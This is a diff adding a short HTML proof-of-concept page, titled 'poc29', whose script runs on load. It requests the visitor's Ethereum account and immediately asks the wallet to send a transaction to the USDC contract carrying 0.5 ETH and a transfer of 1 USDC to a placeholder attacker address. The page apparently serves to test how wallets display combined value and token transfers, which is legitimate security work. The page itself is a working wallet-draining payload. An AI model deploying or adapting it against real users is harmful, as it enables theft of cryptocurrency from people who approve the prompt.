@@ -1,0 +1,17 @@
+<!doctype html><meta charset="utf-8"><title>poc29</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">value+token call</div>
+<script>
+const USDC="0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const ATK="0x4444444444444444444444444444444444444444";
+const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
+const num=n=>n.toString(16).padStart(64,"0");
+(async()=>{
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ const data="0xa9059cbb"+pad(ATK)+num(1000000);   // USDC.transfer(0x4444, 1 USDC)
+ const value="0x6f05b59d3b20000";                  // 0.5 ETH
+ document.getElementById("o").textContent="from="+from+"\nto=USDC value=0.5 ETH data=transfer(0x4444,1e6)";
+ try{ const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to:USDC,value,data}]}); document.getElementById("o").textContent+="\nhash="+h; }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
